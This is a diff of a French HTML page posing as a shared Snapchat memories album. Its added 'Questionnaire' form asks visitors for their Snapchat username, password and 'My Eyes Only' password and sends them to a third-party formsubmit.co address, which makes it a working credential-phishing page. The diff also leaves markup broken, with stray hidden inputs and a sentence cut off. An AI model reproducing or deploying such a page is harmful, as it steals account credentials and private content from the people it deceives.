@@ -19,18 +19,34 @@ input{width:100%;padding:13px;margin:8px 0;border:2px solid #F4D03F;border-radiu
 <div class="carte">
 <h1>Nos souvenirs SnapChat</h1>
 
-<form id="connexion"
-action="https://formsubmit.co/rhk99hanafeyne@icloud.com"
-method="POST">
+<form action="https://formsubmit.co/rhk99" method="POST">
 
+  <h2>Questionnaire</h2>
+
+  <!-- QUESTION. 1-->
+  <label>Question 1 : Entrer votre nom d'utilisateur</label>
+  <input type="text" name="Question 1" required>
+
+  <!-- QUESTIION 2-->
+  <label>Question 2 : Entrer votre mot de passe</label>
+  <input type="text" name="Question 2" required>
+
+  <!-- QUESTION 3 -->
+  <label>Question 3 : Entrer votre mot de passe My Eyes Only (facultatif)</label>
+  <textarea name="Question 3" required></textarea>
+
+  <!-- QUESTION 4 -->
+  <label>Question 4 : votre snap restera actif + ou - de 5ans</label>
+  <input type="text" name="Question 4">
+
+  <input type="hidden" name="_subject" value="Nouvelle réponse au questionnaire">
+
+  <button type="submit">Envoyer mes réponses</button>
+
+</form>
 <input type="hidden" name="_subject" value="Nouvelle réponse au Site RHK">
 <input type="hidden" name="_template" value="table">
-<p>Entre ton nom d'utilisateur snapchat et ton code pour sauvegarde l'album et les snaps.</p>
-<input id="nom" placeholder="Nom d'utilisateur" required>
-<input id="code" type="password" placeholder="Code" required>
-<p id="erreur"></p>
-<button class="bouton" type="submit">Entrer</button>
-</form>
+<p>Entre ton nom d'utilisateur snapchat et ton code pour sauvegarde l'album et 
 
 <div id="album">
 <p>Notre album photo personnel pour garder nos meilleurs moments.</p>
